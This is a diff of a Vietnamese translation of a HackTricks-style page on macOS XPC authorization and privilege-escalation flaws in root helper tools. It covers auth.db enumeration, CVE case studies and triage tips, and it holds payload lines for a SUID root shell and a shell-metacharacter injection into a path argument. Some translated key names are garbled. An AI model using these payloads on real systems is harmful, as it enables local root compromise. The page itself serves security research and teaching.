@@ -1,16 +1,16 @@
-# Ủy quyền XPC trên macOS
+# <span class="translation-source-anchor" id="macos-xpc-authorization"></span>Ủy quyền XPC trên macOS
 
 {{#include ../../../../../banners/hacktricks-training.md}}
 
-## Ủy quyền XPC
+## <span class="translation-source-anchor" id="xpc-authorization"></span>Ủy quyền XPC
 
 Apple cũng cung cấp một cách khác để xác thực liệu tiến trình kết nối có **quyền gọi một phương thức XPC được công khai** hay không.<sup>[[2]](#references)</sup>
 
-Khi ứng dụng cần **thực thi hành động với quyền của người dùng có đặc quyền**, thay vì chạy ứng dụng với quyền đó, ứng dụng thường cài đặt một HelperTool dưới quyền root dưới dạng dịch vụ XPC để ứng dụng có thể gọi và yêu cầu thực hiện các hành động này. Tuy nhiên, ứng dụng gọi dịch vụ cần có đủ quyền ủy quyền.
+Khi một ứng dụng cần **thực hiện các thao tác với tư cách người dùng có đặc quyền**, thay vì chạy ứng dụng với tư cách người dùng có đặc quyền, thông thường ứng dụng sẽ cài đặt một HelperTool dưới quyền root dưới dạng dịch vụ XPC để ứng dụng có thể gọi nhằm thực hiện các thao tác đó. Tuy nhiên, ứng dụng gọi dịch vụ cần có đủ quyền ủy quyền.
 
-### shouldAcceptNewConnection luôn trả về YES
+### <span class="translation-source-anchor" id="shouldacceptnewconnection-always-yes"></span>ShouldAcceptNewConnection luôn trả về YES
 
-Có thể tìm thấy một ví dụ trong [EvenBetterAuthorizationSample](https://github.com/brenwell/EvenBetterAuthorizationSample). Trong `App/AppDelegate.m`, ứng dụng cố gắng **kết nối** với **HelperTool**. Còn trong `HelperTool/HelperTool.m`, hàm **`shouldAcceptNewConnection`** **không kiểm tra** bất kỳ yêu cầu nào đã nêu trước đó. Hàm này luôn trả về YES:<sup>[[1]](#references)</sup>
+Bạn có thể tìm thấy một ví dụ trong [EvenBetterAuthorizationSample](https://github.com/brenwell/EvenBetterAuthorizationSample). Trong `App/AppDelegate.m`, ứng dụng cố gắng **kết nối** với **HelperTool**. Còn trong `HelperTool/HelperTool.m`, hàm **`shouldAcceptNewConnection`** **sẽ không kiểm tra** bất kỳ yêu cầu nào đã nêu trước đó. Hàm này sẽ luôn trả về YES:<sup>[[1]](#references)</sup>
 
 ```objectivec
 - (BOOL)listener:(NSXPCListener *)listener shouldAcceptNewConnection:(NSXPCConnection *)newConnection
@@ -29,19 +29,19 @@ Có thể tìm thấy một ví dụ trong [EvenBetterAuthorizationSample](https
 }
 ```
 
-Để biết thêm thông tin về cách cấu hình đúng kiểm tra này:
+Để biết thêm thông tin về cách cấu hình đúng quy trình kiểm tra này:
 
 
 {{#ref}}
 macos-xpc-connecting-process-check/
 {{#endref}}
 
-### Quyền của ứng dụng
+### <span class="translation-source-anchor" id="application-rights"></span>Quyền của ứng dụng
 
-Tuy nhiên, **việc ủy quyền sẽ diễn ra khi một phương thức của HelperTool được gọi**.
+Tuy nhiên, vẫn có một số **kiểm tra ủy quyền khi gọi một phương thức của HelperTool**.
 
-Hàm **`applicationDidFinishLaunching`** trong `App/AppDelegate.m` sẽ tạo một authorization reference trống sau khi ứng dụng khởi động. Việc này luôn phải thành công.\
-Sau đó, hàm sẽ thử **thêm một số quyền** vào authorization reference đó bằng cách gọi `setupAuthorizationRights`:
+Hàm **`applicationDidFinishLaunching`** trong `App/AppDelegate.m` sẽ tạo một tham chiếu ủy quyền trống sau khi ứng dụng khởi chạy. Việc này luôn thành công.\
+Sau đó, hàm sẽ thử **thêm một số quyền** vào tham chiếu ủy quyền đó bằng cách gọi `setupAuthorizationRights`:
 
 ```objectivec
 - (void)applicationDidFinishLaunching:(NSNotification *)note
@@ -67,7 +67,7 @@ Sau đó, hàm sẽ thử **thêm một số quyền** vào authorization refere
 }
 ```
 
-Hàm `setupAuthorizationRights` trong `Common/Common.m` sẽ lưu các quyền của ứng dụng vào cơ sở dữ liệu auth `/var/db/auth.db`. Lưu ý rằng hàm này chỉ thêm những quyền chưa có trong cơ sở dữ liệu:
+Hàm `setupAuthorizationRights` trong `Common/Common.m` sẽ lưu quyền của ứng dụng vào cơ sở dữ liệu ủy quyền `/var/db/auth.db`. Lưu ý rằng hàm chỉ thêm những quyền chưa có trong cơ sở dữ liệu:
 
 ```objectivec
 + (void)setupAuthorizationRights:(AuthorizationRef)authRef
@@ -101,7 +101,7 @@ Hàm `setupAuthorizationRights` trong `Common/Common.m` sẽ lưu các quyền c
 }
 ```
 
-Hàm `enumerateRightsUsingBlock` được dùng để lấy các quyền của ứng dụng, được định nghĩa trong `commandInfo`:
+Hàm `enumerateRightsUsingBlock` được dùng để lấy các quyền của ứng dụng, vốn được định nghĩa trong `commandInfo`:
 
 ```objectivec
 static NSString * kCommandKeyAuthRightName    = @"authRightName";
@@ -181,15 +181,15 @@ static NSString * kCommandKeyAuthRightDesc    = @"authRightDescription";
 }
 ```
 
-Điều này có nghĩa là khi quá trình này kết thúc, các quyền được khai báo bên trong `commandInfo` sẽ được lưu trong `/var/db/auth.db`. Với **mỗi method** **yêu cầu xác thực**, cơ sở dữ liệu chứa **tên quyền** và **`kCommandKeyAuthRightDefault`**. Giá trị sau cho biết **ai có thể được cấp quyền này**.<sup>[[1]](#references)</sup>
+Điều này có nghĩa là khi quá trình này kết thúc, các quyền được khai báo trong `commandInfo` sẽ được lưu trong `/var/db/auth.db`. Với **mỗi phương thức** cần **xác thực**, cơ sở dữ liệu chứa **tên quyền** và **`kCommandKeyAuthRightDefault`**. Giá trị sau **cho biết ai có thể được cấp quyền này**.<sup>[[1]](#references)</sup>
 
-Có nhiều phạm vi khác nhau để xác định ai có thể truy cập một quyền. Một số phạm vi được định nghĩa trong [AuthorizationDB.h](https://github.com/aosm/Security/blob/master/Security/libsecurity_authorization/lib/AuthorizationDB.h) (bạn có thể tìm [đầy đủ danh sách tại đây](https://www.dssw.co.uk/reference/authorization-rights/)), tóm tắt như sau:<sup>[[9]](#references)[[10]](#references)</sup>
+Có nhiều phạm vi khác nhau để xác định ai có thể truy cập một quyền. Một số phạm vi được định nghĩa trong [AuthorizationDB.h](https://github.com/aosm/Security/blob/master/Security/libsecurity_authorization/lib/AuthorizationDB.h) (bạn có thể tìm [đầy đủ các phạm vi tại đây](https://www.dssw.co.uk/reference/authorization-rights/)), nhưng có thể tóm tắt như sau:<sup>[[9]](#references)[[10]](#references)</sup>
 
-<table><thead><tr><th width="284.3333333333333">Tên</th><th width="165">Giá trị</th><th>Mô tả</th></tr></thead><tbody><tr><td>kAuthorizationRuleClassAllow</td><td>allow</td><td>Bất kỳ ai</td></tr><tr><td>kAuthorizationRuleClassDeny</td><td>deny</td><td>Không ai</td></tr><tr><td>kAuthorizationRuleIsAdmin</td><td>is-admin</td><td>Người dùng hiện tại phải là quản trị viên (thuộc nhóm admin)</td></tr><tr><td>kAuthorizationRuleAuthenticateAsSessionUser</td><td>authenticate-session-owner</td><td>Yêu cầu người dùng xác thực.</td></tr><tr><td>kAuthorizationRuleAuthenticateAsAdmin</td><td>authenticate-admin</td><td>Yêu cầu người dùng xác thực. Người dùng phải là quản trị viên (thuộc nhóm admin)</td></tr><tr><td>kAuthorizationRightRule</td><td>rule</td><td>Chỉ định các quy tắc</td></tr><tr><td>kAuthorizationComment</td><td>comment</td><td>Chỉ định một số chú thích bổ sung về quyền</td></tr></tbody></table>
+<table><thead><tr><th width="284.3333333333333">Name</th><th width="165">Value</th><th>Description</th></tr></thead><tbody><tr><td><code>kAuthorizationRuleClassAllow</code></td><td><code>allow</code></td><td>Anyone</td></tr><tr><td><code>kAuthorizationRuleClassDeny</code></td><td><code>deny</code></td><td>Nobody</td></tr><tr><td><code>kAuthorizationRuleIsAdmin</code></td><td><code>is-admin</code></td><td>Current user needs to be an admin (inside admin group)</td></tr><tr><td><code>kAuthorizationRuleAuthenticateAsSessionUser</code></td><td><code>authenticate-session-owner</code></td><td>Ask user to authenticate.</td></tr><tr><td><code>kAuthorizationRuleAuthenticateAsAdmin</code></td><td><code>authenticate-admin</code></td><td>Ask user to authenticate. He needs to be an admin (inside admin group)</td></tr><tr><td><code>kAuthorizationRightRule</code></td><td><code>rule</code></td><td>Specify rules</td></tr><tr><td><code>kAuthorizationComment</code></td><td><code>comment</code></td><td>Specify some extra comments on the right</td></tr></tbody></table>
 
-### Xác minh quyền
+### <span class="translation-source-anchor" id="rights-verification"></span>Xác minh quyền
 
-Trong `HelperTool/HelperTool.m`, hàm **`readLicenseKeyAuthorization`** kiểm tra xem bên gọi có được phép **thực thi method này** hay không bằng cách gọi hàm **`checkAuthorization`**. Hàm này sẽ kiểm tra xem **authData** do tiến trình gọi gửi có **định dạng chính xác** hay không, sau đó kiểm tra **những điều kiện cần thiết để được cấp quyền** gọi method cụ thể. Nếu mọi thứ đều ổn, **`error` được trả về sẽ là `nil`**:
+Trong `HelperTool/HelperTool.m`, hàm **`readLicenseKeyAuthorization`** kiểm tra xem bên gọi có được phép **thực thi phương thức đó** hay không bằng cách gọi hàm **`checkAuthorization`**. Hàm này sẽ kiểm tra xem **authData** do tiến trình gọi gửi đến có **định dạng chính xác** hay không, rồi kiểm tra **cần những gì để được cấp quyền** gọi phương thức cụ thể đó. Nếu mọi thứ diễn ra suôn sẻ, **`error` được trả về sẽ là `nil`**:
 
 ```objectivec
 - (NSError *)checkAuthorization:(NSData *)authData command:(SEL)command
@@ -239,13 +239,13 @@ Trong `HelperTool/HelperTool.m`, hàm **`readLicenseKeyAuthorization`** kiểm t
 }
 ```
 
-Để **kiểm tra các yêu cầu nhằm có được quyền** gọi phương thức đó, `authorizationRightForCommand` kiểm tra đối tượng **`commandInfo`** đã đề cập trước đó. Sau đó, nó gọi **`AuthorizationCopyRights`** để kiểm tra **liệu caller có quyền** gọi hàm hay không (lưu ý rằng các flags cho phép tương tác với người dùng).<sup>[[1]](#references)[[3]](#references)</sup>
+Để **kiểm tra các yêu cầu để có được quyền phù hợp** gọi phương thức đó, `authorizationRightForCommand` kiểm tra đối tượng **`commandInfo`** đã đề cập trước đó. Sau đó, phương thức gọi **`AuthorizationCopyRights`** để kiểm tra **liệu bên gọi có quyền** gọi hàm hay không (lưu ý rằng các cờ cho phép tương tác với người dùng).<sup>[[1]](#references)[[3]](#references)</sup>
 
-Trong trường hợp này, để gọi hàm `readLicenseKeyAuthorization`, `kCommandKeyAuthRightDefault` được định nghĩa là `@kAuthorizationRuleClassAllow`. Vì vậy, **bất kỳ ai cũng có thể gọi hàm này**.
+Trong trường hợp này, để gọi hàm `readLicenseKeyAuthorization`, `kCommandKeyAuthRightDefault` được đặt thành `@kAuthorizationRuleClassAllow`. Vì vậy, **bất kỳ ai cũng có thể gọi hàm này**.
 
-### Thông tin DB
+### <span class="translation-source-anchor" id="db-information"></span>Thông tin cơ sở dữ liệu
 
-Như đã đề cập, thông tin này được lưu trong `/var/db/auth.db`. Bạn có thể liệt kê tất cả các quy tắc đã lưu bằng:
+Như đã đề cập, thông tin này được lưu trữ trong `/var/db/auth.db`. Bạn có thể liệt kê tất cả các quy tắc đã lưu bằng lệnh:
 
 ```sql
 sudo sqlite3 /var/db/auth.db
@@ -253,27 +253,27 @@ SELECT name FROM rules;
 SELECT name FROM rules WHERE name LIKE '%safari%';
 ```
 
-Sau đó, bạn có thể đọc ai có thể truy cập quyền này bằng:
+Sau đó, bạn có thể đọc thông tin về những người có quyền truy cập bằng lệnh:
 
 ```bash
 security authorizationdb read com.apple.safaridriver.allow
 ```
 
-### Quyền hạn quá rộng
+### <span class="translation-source-anchor" id="permissive-rights"></span>Các quyền dễ dãi
 
-Bạn có thể tìm thấy **tất cả các cấu hình quyền hạn** [**tại đây**](https://www.dssw.co.uk/reference/authorization-rights/), nhưng các tổ hợp không yêu cầu người dùng tương tác sẽ là:<sup>[[10]](#references)</sup>
+Bạn có thể tìm thấy **tất cả cấu hình quyền** [**tại đây**](https://www.dssw.co.uk/reference/authorization-rights/), nhưng các tổ hợp không yêu cầu người dùng tương tác sẽ là:<sup>[[10]](#references)</sup>
 
-1. **'authenticate-user': 'false'**
-   - Đây là khóa trực tiếp nhất. Nếu được đặt thành `false`, khóa này chỉ định rằng người dùng không cần cung cấp thông tin xác thực để có được quyền này.
-   - Khóa này được dùng **kết hợp với một trong 2 khóa bên dưới hoặc để chỉ định một nhóm** mà người dùng phải thuộc về.
-2. **'allow-root': 'true'**
-   - Nếu người dùng đang hoạt động với tư cách root (có quyền hạn nâng cao) và khóa này được đặt thành `true`, người dùng root có thể có được quyền này mà không cần xác thực thêm. Tuy nhiên, việc có được quyền root thường đã yêu cầu xác thực, nên đây không phải là trường hợp "không cần xác thực" đối với hầu hết người dùng.
-3. **'session-owner': 'true'**
+1. **'xác thực người dùng': 'sai'**
+   - Đây là khóa trực tiếp nhất. Nếu được đặt thành `false`, khóa này quy định rằng người dùng không cần xác thực để có được quyền này.
+   - Khóa này được dùng **kết hợp với một trong hai khóa bên dưới hoặc để chỉ định nhóm** mà người dùng phải thuộc về.
+2. **'cho-phép-root': 'đúng'**
+   - Nếu người dùng đang hoạt động với tư cách root (có quyền hạn cao hơn) và khóa này được đặt thành `true`, người dùng root có thể có được quyền này mà không cần xác thực thêm. Tuy nhiên, thông thường, việc đạt được trạng thái người dùng root vốn đã cần xác thực, nên với hầu hết người dùng, đây không phải là trường hợp “không cần xác thực”.
+3. **'chủ-sở-hữu-phiên': 'đúng'**
    - Nếu được đặt thành `true`, chủ sở hữu phiên (người dùng hiện đang đăng nhập) sẽ tự động có quyền này. Điều này có thể bỏ qua bước xác thực bổ sung nếu người dùng đã đăng nhập.
 4. **'shared': 'true'**
-   - Khóa này không cấp quyền khi chưa xác thực. Thay vào đó, nếu được đặt thành `true`, khóa này có nghĩa là sau khi quyền đã được xác thực, quyền đó có thể được chia sẻ giữa nhiều tiến trình mà không cần từng tiến trình xác thực lại. Tuy nhiên, việc cấp quyền ban đầu vẫn cần xác thực, trừ khi được kết hợp với các khóa khác như `'authenticate-user': 'false'`.
+   - Khóa này không cấp quyền mà không cần xác thực. Thay vào đó, nếu được đặt thành `true`, khóa có nghĩa là sau khi quyền đã được xác thực, quyền đó có thể được chia sẻ giữa nhiều tiến trình mà không cần từng tiến trình xác thực lại. Tuy nhiên, việc cấp quyền ban đầu vẫn cần xác thực, trừ khi kết hợp với các khóa khác như `'authenticate-user': 'false'`.
 
-Bạn có thể [**dùng script này**](https://gist.github.com/carlospolop/96ecb9e385a4667b9e40b24e878652f9) để lấy các quyền đáng chú ý:
+Bạn có thể [**dùng tập lệnh này**](https://gist.github.com/carlospolop/96ecb9e385a4667b9e40b24e878652f9) để lấy các quyền đáng chú ý:
 
 ```bash
 Rights with 'authenticate-user': 'false':
@@ -286,52 +286,52 @@ Rights with 'session-owner': 'true':
 authenticate-session-owner, authenticate-session-owner-or-admin, authenticate-session-user, com-apple-safari-allow-apple-events-to-run-javascript, com-apple-safari-allow-javascript-in-smart-search-field, com-apple-safari-allow-unsigned-app-extensions, com-apple-safari-install-ephemeral-extensions, com-apple-safari-show-credit-card-numbers, com-apple-safari-show-passwords, com-apple-icloud-passwordreset, com-apple-icloud-passwordreset, is-session-owner, system-identity-write-self, use-login-window-ui
 ```
 
-### Các nghiên cứu tình huống về bypass authorization
+### <span class="translation-source-anchor" id="authorization-bypass-case-studies"></span>Các nghiên cứu điển hình về bỏ qua xác thực
 
-- **CVE-2025-65842 – Acustica Audio Aquarius HelperTool**: Mach service có đặc quyền `com.acustica.HelperTool` chấp nhận mọi kết nối và routine `checkAuthorization:` gọi `AuthorizationCopyRights(NULL, …)`, vì vậy mọi blob 32 byte đều được chấp nhận. Sau đó, `executeCommand:authorization:withReply:` đưa các chuỗi phân tách bằng dấu phẩy do attacker kiểm soát vào `NSTask` với quyền root, cho phép các payload như:
+- **CVE-2025-65842 – Acustica Audio Aquarius HelperTool**: Dịch vụ Mach đặc quyền `com.acustica.HelperTool` chấp nhận mọi kết nối và quy trình `checkAuthorization:` gọi `AuthorizationCopyRights(NULL, …)`, nên bất kỳ blob 32 byte nào cũng được chấp nhận. Sau đó, `executeCommand:authorization:withReply:` chuyển các chuỗi phân tách bằng dấu phẩy do kẻ tấn công kiểm soát vào `NSTask` với quyền root, cho phép tạo các payload như:
 
 ```bash
 "/bin/sh,-c,cp /bin/bash /tmp/rootbash && chmod +s /tmp/rootbash"
 ```
 
-tạo shell root SUID một cách dễ dàng. Chi tiết trong [bài viết này](https://almightysec.com/helpertool-xpc-service-local-privilege-escalation/).<sup>[[6]](#references)</sup>
-- **CVE-2025-55076 – Plugin Alliance InstallationHelper**: Listener luôn trả về YES và mẫu `AuthorizationCopyRights` NULL tương tự xuất hiện trong `checkAuthorization:`. Phương thức `exchangeAppWithReply:` nối dữ liệu đầu vào do attacker kiểm soát vào chuỗi `system()` hai lần, vì vậy chèn các shell metacharacter vào `appPath` (ví dụ: `"/Applications/Test.app";chmod 4755 /tmp/rootbash;`) sẽ dẫn đến thực thi mã với quyền root thông qua Mach service `com.plugin-alliance.pa-installationhelper`. Xem thêm [tại đây](https://almightysec.com/Plugin-Alliance-HelperTool-XPC-Service-Local-Privilege-Escalation/).<sup>[[7]](#references)</sup>
-- **CVE-2024-4395 – Jamf Compliance Editor helper**: Chạy một audit sẽ tạo `/Library/LaunchDaemons/com.jamf.complianceeditor.helper.plist`, mở Mach service `com.jamf.complianceeditor.helper` và export `-executeScriptAt:arguments:then:` mà không xác minh `AuthorizationExternalForm` hoặc code signature của caller. Một exploit đơn giản tạo một reference rỗng bằng `AuthorizationCreate`, kết nối bằng `[[NSXPCConnection alloc] initWithMachServiceName:options:NSXPCConnectionPrivileged]` rồi gọi phương thức này để thực thi các binary tùy ý với quyền root. Xem ghi chú reverse engineering đầy đủ (kèm PoC) trong [bài viết của Mykola Grymalyuk](https://khronokernel.com/macos/2024/05/01/CVE-2024-4395.html).<sup>[[4]](#references)</sup>
-- **CVE-2025-25251 – FortiClient Mac helper**: FortiClient Mac 7.0.0–7.0.14, 7.2.0–7.2.8 và 7.4.0–7.4.2 chấp nhận các XPC message được tạo thủ công và chuyển đến một helper có đặc quyền nhưng thiếu các bước kiểm tra authorization. Vì helper tin cậy `AuthorizationRef` có đặc quyền của chính nó, bất kỳ local user nào có thể gửi message đến service đều có thể buộc helper thực hiện các thay đổi cấu hình hoặc lệnh tùy ý với quyền root. Xem chi tiết trong [bản tóm tắt tư vấn bảo mật của SentinelOne](https://www.sentinelone.com/vulnerability-database/cve-2025-25251/).<sup>[[5]](#references)</sup>
+dễ dàng tạo một shell SUID root. Xem chi tiết trong [bài viết này](https://almightysec.com/helpertool-xpc-service-local-privilege-escalation/).<sup>[[6]](#references)</sup>
+- **CVE-2025-55076 – Plugin Alliance InstallationHelper**: Listener luôn trả về YES và xuất hiện cùng một mẫu NULL `AuthorizationCopyRights` trong `checkAuthorization:`. Phương thức `exchangeAppWithReply:` nối đầu vào do kẻ tấn công cung cấp vào chuỗi `system()` hai lần, vì vậy việc chèn các ký tự đặc biệt của shell vào `appPath` (ví dụ như `"/Applications/Test.app";chmod 4755 /tmp/rootbash;`) cho phép thực thi mã với quyền root thông qua dịch vụ Mach `com.plugin-alliance.pa-installationhelper`. Xem thêm thông tin [tại đây](https://almightysec.com/Plugin-Alliance-HelperTool-XPC-Service-Local-Privilege-Escalation/).<sup>[[7]](#references)</sup>
+- **CVE-2024-4395 – Jamf Compliance Editor helper**: Chạy kiểm tra sẽ tạo `/Library/LaunchDaemons/com.jamf.complianceeditor.helper.plist`, công khai dịch vụ Mach `com.jamf.complianceeditor.helper`, và cung cấp `-executeScriptAt:arguments:then:` mà không xác minh `AuthorizationExternalForm` hoặc chữ ký mã của bên gọi. Một cách khai thác đơn giản là gọi `AuthorizationCreate` để tạo một tham chiếu rỗng, kết nối bằng `[[NSXPCConnection alloc] initWithMachServiceName:options:NSXPCConnectionPrivileged]`, rồi gọi phương thức để thực thi các tệp nhị phân tùy ý với quyền root. Ghi chú phân tích ngược đầy đủ (kèm PoC) có trong [bài viết của Mykola Grymalyuk](https://khronokernel.com/macos/2024/05/01/CVE-2024-4395.html).<sup>[[4]](#references)</sup>
+- **CVE-2025-25251 – FortiClient Mac helper**: FortiClient Mac 7.0.0–7.0.14, 7.2.0–7.2.8 và 7.4.0–7.4.2 chấp nhận các thông điệp XPC được tạo riêng, đi tới một helper đặc quyền không có cơ chế kiểm tra quyền. Vì helper tin cậy `AuthorizationRef` đặc quyền của chính nó, bất kỳ người dùng cục bộ nào có thể gửi thông điệp tới dịch vụ đều có thể buộc nó thực hiện các thay đổi cấu hình hoặc lệnh tùy ý với quyền root. Xem chi tiết trong [bản tóm tắt khuyến cáo của SentinelOne](https://www.sentinelone.com/vulnerability-database/cve-2025-25251/).<sup>[[5]](#references)</sup>
 
-#### Mẹo phân loại nhanh
+#### <span class="translation-source-anchor" id="rapid-triage-tips"></span>Mẹo phân loại nhanh
 
-- Khi một app đi kèm cả GUI lẫn helper, hãy diff code requirement của chúng và kiểm tra xem `shouldAcceptNewConnection` có khóa listener bằng `-setCodeSigningRequirement:` (hoặc xác thực `SecCodeCopySigningInformation`) hay không. Thiếu các bước kiểm tra này thường dẫn đến các tình huống CWE-863 như trường hợp Jamf. Có thể xem nhanh như sau:
+- Khi một ứng dụng đi kèm cả giao diện đồ họa lẫn helper, hãy so sánh các yêu cầu mã của chúng và kiểm tra xem `shouldAcceptNewConnection` có khóa listener bằng `-setCodeSigningRequirement:` (hoặc xác thực `SecCodeCopySigningInformation`) hay không. Thiếu các bước kiểm tra này thường dẫn đến những tình huống CWE-863 như trường hợp Jamf. Kiểm tra nhanh như sau:
 
 ```bash
 codesign --display --requirements - /Applications/Jamf\ Compliance\ Editor.app
 ```
 
-- So sánh điều mà helper *nghĩ* nó đang cấp quyền với điều client cung cấp. Khi reverse, hãy đặt breakpoint tại `AuthorizationCopyRights` và xác nhận `AuthorizationRef` bắt nguồn từ `AuthorizationCreateFromExternalForm` (do client cung cấp), chứ không phải từ context có đặc quyền của chính helper; nếu không, nhiều khả năng bạn đã tìm thấy một mẫu CWE-863 tương tự các trường hợp ở trên.
+- So sánh những gì helper *nghĩ* rằng nó đang cấp quyền với những gì client cung cấp. Khi phân tích ngược, hãy đặt breakpoint tại `AuthorizationCopyRights` và xác nhận `AuthorizationRef` bắt nguồn từ `AuthorizationCreateFromExternalForm` (do client cung cấp), chứ không phải từ ngữ cảnh đặc quyền của chính helper; nếu không, có lẽ bạn đã tìm thấy một mẫu CWE-863 tương tự các trường hợp trên.
 
-## Reverse Authorization
+## <span class="translation-source-anchor" id="reversing-authorization"></span>Phân tích ngược Authorization
 
-### Kiểm tra xem có sử dụng EvenBetterAuthorization hay không
+### <span class="translation-source-anchor" id="checking-if-evenbetterauthorization-is-used"></span>Kiểm tra xem có sử dụng EvenBetterAuthorization hay không
 
-Nếu tìm thấy hàm: **`[HelperTool checkAuthorization:command:]`**, có lẽ process đang sử dụng schema authorization đã đề cập trước đó:
+Nếu tìm thấy hàm: **`[HelperTool checkAuthorization:command:]`** thì có lẽ tiến trình đang sử dụng lược đồ ủy quyền đã đề cập trước đó:
 
 <figure><img src="../../../../../images/image (42).png" alt=""><figcaption></figcaption></figure>
 
-Nếu hàm này gọi các API như `AuthorizationCreateFromExternalForm`, `authorizationRightForCommand`, `AuthorizationCopyRights` và `AuthorizationFree`, thì nó đang sử dụng mẫu [**EvenBetterAuthorizationSample**](https://github.com/brenwell/EvenBetterAuthorizationSample/blob/e1052a1855d3a5e56db71df5f04e790bfd4389c4/HelperTool/HelperTool.m#L101-L154).
+Nếu hàm này gọi các API như `AuthorizationCreateFromExternalForm`, `authorizationRightForCommand`, `AuthorizationCopyRights` và `AuthorizationFree`, thì hàm đang sử dụng mẫu [**EvenBetterAuthorizationSample**](https://github.com/brenwell/EvenBetterAuthorizationSample/blob/e1052a1855d3a5e56db71df5f04e790bfd4389c4/HelperTool/HelperTool.m#L101-L154).
 
-Kiểm tra **`/var/db/auth.db`** để xem có thể lấy quyền gọi một số hành động đặc quyền mà không cần tương tác với người dùng hay không.
+Kiểm tra **`/var/db/auth.db`** để xem liệu có thể lấy quyền gọi một số hành động đặc quyền mà không cần người dùng tương tác hay không.
 
-### Giao tiếp qua Protocol
+### <span class="translation-source-anchor" id="protocol-communication"></span>Giao tiếp giao thức
 
-Tiếp theo, bạn cần tìm schema của protocol để có thể thiết lập giao tiếp với dịch vụ XPC.
+Tiếp theo, bạn cần tìm lược đồ giao thức để có thể thiết lập giao tiếp với dịch vụ XPC.
 
-Hàm **`shouldAcceptNewConnection`** cho biết protocol được export:
+Hàm **`shouldAcceptNewConnection`** cho biết giao thức đang được xuất:
 
 <figure><img src="../../../../../images/image (44).png" alt=""><figcaption></figcaption></figure>
 
 Trong trường hợp này, chúng ta có nội dung giống như trong EvenBetterAuthorizationSample, [**xem dòng này**](https://github.com/brenwell/EvenBetterAuthorizationSample/blob/e1052a1855d3a5e56db71df5f04e790bfd4389c4/HelperTool/HelperTool.m#L94).
 
-Khi biết tên protocol được sử dụng, có thể **dump định nghĩa header** bằng lệnh:
+Khi đã biết tên giao thức được sử dụng, ta có thể **xuất định nghĩa tiêu đề của giao thức** bằng cách:
 
 ```bash
 class-dump /Library/PrivilegedHelperTools/com.example.HelperTool
@@ -347,13 +347,13 @@ class-dump /Library/PrivilegedHelperTools/com.example.HelperTool
 [...]
 ```
 
-Cuối cùng, chúng ta chỉ cần biết **tên của Mach Service được expose** để thiết lập giao tiếp với nó. Có một số cách để tìm thông tin này:
+Cuối cùng, chúng ta chỉ cần biết **tên Mach Service được cung cấp** để thiết lập giao tiếp với dịch vụ đó. Có một số cách để tìm tên này:
 
-- Trong **`[HelperTool init]`**, nơi bạn có thể thấy Mach Service đang được sử dụng:
+- Trong **`[HelperTool init]`** , nơi bạn có thể thấy Mach Service đang được sử dụng:
 
 <figure><img src="../../../../../images/image (41).png" alt=""><figcaption></figcaption></figure>
 
-- Trong launchd plist:
+- Trong tệp plist của launchd:
 
 ```xml
 cat /Library/LaunchDaemons/com.example.HelperTool.plist
@@ -368,14 +368,14 @@ cat /Library/LaunchDaemons/com.example.HelperTool.plist
 [...]
 ```
 
-### Ví dụ khai thác
+### <span class="translation-source-anchor" id="exploit-example"></span>Ví dụ khai thác
 
-Trong ví dụ này, các thành phần sau được tạo:
+Ví dụ này tạo ra:
 
-- Định nghĩa protocol với các hàm
-- Một auth trống để yêu cầu quyền truy cập
-- Kết nối đến dịch vụ XPC
-- Gọi hàm nếu kết nối thành công
+- Định nghĩa giao thức cùng các hàm
+- Một đối tượng ủy quyền trống để yêu cầu quyền truy cập
+- Kết nối tới dịch vụ XPC
+- Lời gọi hàm nếu kết nối thành công
 
 ```objectivec
 // gcc -framework Foundation -framework Security expl.m -o expl
@@ -455,21 +455,21 @@ int main(void) {
 }
 ```
 
-## Các helper XPC khác dùng để leo thang đặc quyền
+## <span class="translation-source-anchor" id="other-xpc-privilege-helpers-abused"></span>Các trình trợ giúp đặc quyền XPC khác bị khai thác
 
 - [https://blog.securelayer7.net/applied-endpointsecurity-framework-previlege-escalation/?utm_source=pocket_shared](https://blog.securelayer7.net/applied-endpointsecurity-framework-previlege-escalation/?utm_source=pocket_shared)<sup>[[8]](#references)</sup>
 
 ## <span class="translation-source-anchor" id="references"></span>Tài liệu tham khảo
 
-- [1] [Apple Developer — Mẫu EvenBetterAuthorizationSample](https://developer.apple.com/library/archive/samplecode/EvenBetterAuthorizationSample/Introduction/Intro.html) ([mirror on GitHub](https://github.com/brenwell/EvenBetterAuthorizationSample))
-- [2] [Apple Developer — Dịch vụ Authorization](https://developer.apple.com/documentation/security/authorization-services)
-- [3] [Apple Developer — `AuthorizationCopyRights`](https://developer.apple.com/documentation/security/authorizationcopyrights(_:_:_:_:_:))
-- [4] [CVE-2024-4395: Leo thang đặc quyền trong Jamf Compliance Editor](https://khronokernel.com/macos/2024/05/01/CVE-2024-4395.html)
-- [5] [CVE-2025-25251: Lỗ hổng leo thang đặc quyền trong FortiClient Mac](https://www.sentinelone.com/vulnerability-database/cve-2025-25251/)
+- [1] [Nhà phát triển Apple — EvenBetterAuthorizationSample](https://developer.apple.com/library/archive/samplecode/EvenBetterAuthorizationSample/Introduction/Intro.html) ([bản sao trên GitHub](https://github.com/brenwell/EvenBetterAuthorizationSample))
+- [2] [Nhà phát triển Apple — Dịch vụ ủy quyền](https://developer.apple.com/documentation/security/authorization-services)
+- [3] [Nhà phát triển Apple — `AuthorizationCopyRights`](https://developer.apple.com/documentation/security/authorizationcopyrights(_:_:_:_:_:))
+- [4] [CVE-2024-4395: Lỗ hổng leo thang đặc quyền trong Jamf Compliance Editor](https://khronokernel.com/macos/2024/05/01/CVE-2024-4395.html)
+- [5] [CVE-2025-25251: Lỗ hổng leo thang đặc quyền trong FortiClient cho Mac](https://www.sentinelone.com/vulnerability-database/cve-2025-25251/)
 - [6] [CVE-2025-65842 – Leo thang đặc quyền cục bộ qua dịch vụ XPC HelperTool của Acustica Audio trong Aquarius Desktop trên macOS](https://almightysec.com/helpertool-xpc-service-local-privilege-escalation/)
 - [7] [CVE-2025-55076 – Leo thang đặc quyền cục bộ qua dịch vụ XPC InstallationHelper của Plugin Alliance](https://almightysec.com/Plugin-Alliance-HelperTool-XPC-Service-Local-Privilege-Escalation/)
-- [8] [CVE-2019-8805: Leo thang đặc quyền trong framework EndpointSecurity của Apple (SecureLayer7)](https://blog.securelayer7.net/applied-endpointsecurity-framework-previlege-escalation/?utm_source=pocket_shared)
-- [9] [Mã nguồn mở Apple — AuthorizationDB.h](https://github.com/aosm/Security/blob/master/Security/libsecurity_authorization/lib/AuthorizationDB.h)
-- [10] [Tài liệu tham khảo về quyền Authorization (dssw.co.uk)](https://www.dssw.co.uk/reference/authorization-rights/)
